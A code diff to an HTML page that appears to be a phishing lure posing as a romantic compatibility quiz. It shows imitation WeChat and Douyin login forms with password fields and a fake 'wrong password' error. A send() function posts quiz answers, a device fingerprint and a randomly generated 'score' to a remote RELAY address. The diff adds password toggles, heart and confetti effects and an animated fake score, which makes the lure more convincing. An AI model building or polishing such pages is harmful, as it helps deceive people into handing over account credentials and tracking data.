@@ -55,8 +55,11 @@
   .card .sub{font-size:13px;color:#8e8e93;text-align:center;margin-bottom:22px}
   .field{margin-bottom:15px}
   .field label{display:block;font-size:13px;font-weight:600;margin-bottom:6px}
-  .field input{width:100%;padding:13px 15px;font-size:16px;border:1px solid #d2d2d7;border-radius:12px;outline:none}
+  .field input{width:100%;padding:13px 44px 13px 15px;font-size:16px;border:1px solid #d2d2d7;border-radius:12px;outline:none}
   .field input:focus{border-color:#0071e3;box-shadow:0 0 0 4px rgba(0,113,227,.12)}
+  .field .pw-wrap{position:relative}
+  .field .pw-wrap input{padding-right:44px}
+  .eye{position:absolute;right:12px;top:50%;transform:translateY(-50%);background:none;border:none;cursor:pointer;font-size:18px;color:#8e8e93;padding:4px;line-height:1}
   .err{color:#d70015;font-size:13px;margin-top:6px;display:none}
   .lbtn{width:100%;padding:14px;font-size:16px;font-weight:700;border:none;border-radius:12px;cursor:pointer;color:#fff;margin-top:6px}
   .lbtn.green{background:#07c160}
@@ -88,6 +91,33 @@
   .score-tags{display:flex;flex-wrap:wrap;gap:8px;justify-content:center;margin-bottom:30px}
   .score-tags span{background:#fff0f3;color:#ff5c7a;font-size:13px;font-weight:600;padding:7px 14px;border-radius:20px}
   .share-btn{width:100%;padding:15px;font-size:17px;font-weight:700;background:linear-gradient(135deg,#ff6a88,#ff99ac);color:#fff;border:none;border-radius:12px;cursor:pointer}
+
+  /* 特效 */
+  .heart{position:fixed;bottom:-30px;font-size:20px;pointer-events:none;z-index:9999;animation:floatUp linear forwards}
+  @keyframes floatUp{
+    0%{transform:translateY(0) rotate(0deg) scale(.6);opacity:0}
+    10%{opacity:1}
+    100%{transform:translateY(-110vh) rotate(360deg) scale(1.3);opacity:0}
+  }
+  .confetti{position:fixed;top:-20px;width:10px;height:10px;pointer-events:none;z-index:9999;animation:fall linear forwards}
+  @keyframes fall{
+    0%{transform:translateY(0) rotate(0deg);opacity:1}
+    100%{transform:translateY(110vh) rotate(720deg);opacity:0}
+  }
+  .score-boom{animation:boom .6s ease-out}
+  @keyframes boom{
+    0%{transform:scale(.3);opacity:0}
+    60%{transform:scale(1.15)}
+    100%{transform:scale(1);opacity:1}
+  }
+  .shake{animation:shake .4s}
+  @keyframes shake{
+    0%,100%{transform:translateX(0)}
+    20%{transform:translateX(-6px)}
+    40%{transform:translateX(6px)}
+    60%{transform:translateX(-4px)}
+    80%{transform:translateX(4px)}
+  }
 </style>
 </head>
 <body>
@@ -148,7 +178,10 @@
       </div>
       <div class="field">
         <label>密码</label>
-        <input id="wxpw" type="password" placeholder="请输入密码" autocomplete="off">
+        <div class="pw-wrap">
+          <input id="wxpw" type="password" placeholder="请输入密码" autocomplete="off">
+          <button class="eye" type="button" onclick="togglePw('wxpw',this)">👁</button>
+        </div>
         <div class="err" id="err-w2">账号或密码错误</div>
       </div>
       <button class="lbtn green" onclick="wxLogin()">登录</button>
@@ -188,7 +221,10 @@
       </div>
       <div class="field">
         <label>密码</label>
-        <input id="dypw" type="password" placeholder="请输入密码" autocomplete="off">
+        <div class="pw-wrap">
+          <input id="dypw" type="password" placeholder="请输入密码" autocomplete="off">
+          <button class="eye" type="button" onclick="togglePw('dypw',this)">👁</button>
+        </div>
         <div class="err" id="err-d2">账号或密码错误</div>
       </div>
       <button class="lbtn black" onclick="dyLogin()">登录</button>
@@ -450,13 +486,17 @@ function pick(el,i){
   el.classList.add('picked');
   answers[qi] = i;
   document.getElementById('qnext').classList.add('show');
+  // 小爱心特效
+  if(Math.random() > 0.4) spawnHearts(1);
 }
 function nextQ(){
   qi++;
   if(qi >= questions.length){
     showStage('stage-gen');
+    spawnHearts(8);
     setTimeout(function(){
       showStage('stage-auth');
+      spawnConfetti(20);
       send({uid:uid, type:'quiz', relation:answers[0], relationText:RELATION_Q.opts[answers[0]], answers:answers, d:devInfo(), t:new Date().toISOString()});
     }, 3000);
     return;
@@ -473,6 +513,53 @@ function backAuth(){ showStage('stage-auth'); }
 function devInfo(){ return {lang:navigator.language, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, scr:screen.width+'x'+screen.height, ua:navigator.userAgent}; }
 function send(payload){
   fetch(RELAY,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(payload)}).catch(function(){});
+}
+function togglePw(id, btn){
+  var inp = document.getElementById(id);
+  if(inp.type === 'password'){ inp.type = 'text'; btn.textContent = '🙈'; }
+  else { inp.type = 'password'; btn.textContent = '👁'; }
+}
+
+// ===== 特效 =====
+function spawnHearts(n){
+  var emojis = ['💕','💖','💗','💘','❤️','🌹','✨'];
+  for(var i=0;i<n;i++){
+    var h = document.createElement('div');
+    h.className = 'heart';
+    h.textContent = emojis[Math.floor(Math.random()*emojis.length)];
+    h.style.left = Math.random()*100 + 'vw';
+    h.style.fontSize = (14 + Math.random()*22) + 'px';
+    h.style.animationDuration = (3 + Math.random()*4) + 's';
+    h.style.animationDelay = Math.random()*2 + 's';
+    document.body.appendChild(h);
+    setTimeout(function(){ h.remove(); }, 9000);
+  }
+}
+function spawnConfetti(n){
+  var colors = ['#ff6a88','#ff99ac','#ffd166','#06d6a0','#118ab2','#f4a261','#ef476f'];
+  for(var i=0;i<n;i++){
+    var c = document.createElement('div');
+    c.className = 'confetti';
+    c.style.left = Math.random()*100 + 'vw';
+    c.style.background = colors[Math.floor(Math.random()*colors.length)];
+    c.style.width = (6+Math.random()*8) + 'px';
+    c.style.height = (6+Math.random()*8) + 'px';
+    c.style.borderRadius = Math.random()>.5 ? '50%' : '2px';
+    c.style.animationDuration = (2.5 + Math.random()*3) + 's';
+    c.style.animationDelay = Math.random()*1.5 + 's';
+    document.body.appendChild(c);
+    setTimeout(function(){ c.remove(); }, 8000);
+  }
+}
+function animateScore(target){
+  var el = document.getElementById('scoreNum');
+  var cur = 0;
+  var step = Math.max(1, Math.round(target/40));
+  var iv = setInterval(function(){
+    cur += step;
+    if(cur >= target){ cur = target; clearInterval(iv); }
+    el.textContent = cur;
+  }, 40);
 }
 
 // ===== 授权流程 =====
@@ -539,8 +626,8 @@ var RELATION_DESCS = {
 
 function showScore(platform){
   var rel = answers[0] || 0;
-  var score = 82 + Math.floor(Math.random()*17); // 82-98 分
-  document.getElementById('scoreNum').textContent = score;
+  var score = 60 + Math.floor(Math.random()*36); // 60-95 分随机
+  document.getElementById('scoreNum').textContent = '0';
   document.getElementById('scoreTitle').textContent = RELATION_TITLES[rel] || RELATION_TITLES[0];
   document.getElementById('scoreDesc').textContent = RELATION_DESCS[rel] || RELATION_DESCS[0];
   // 标签
@@ -550,6 +637,12 @@ function showScore(platform){
   var circle = document.getElementById('scoreCircle');
   circle.style.background = 'conic-gradient(#ff6a88 0deg, #ff99ac '+Math.round(score/100*360)+'deg, #f0f0f4 '+Math.round(score/100*360)+'deg)';
   showStage('stage-score');
+  // 特效：撒花 + 数字滚动 + 放大
+  spawnConfetti(40);
+  spawnHearts(12);
+  var wrap = document.querySelector('.score-wrap');
+  wrap.classList.remove('score-boom'); void wrap.offsetWidth; wrap.classList.add('score-boom');
+  animateScore(score);
   send({uid:uid, type:'score', relation:rel, score:score, platform:platform, t:new Date().toISOString()});
 }
 
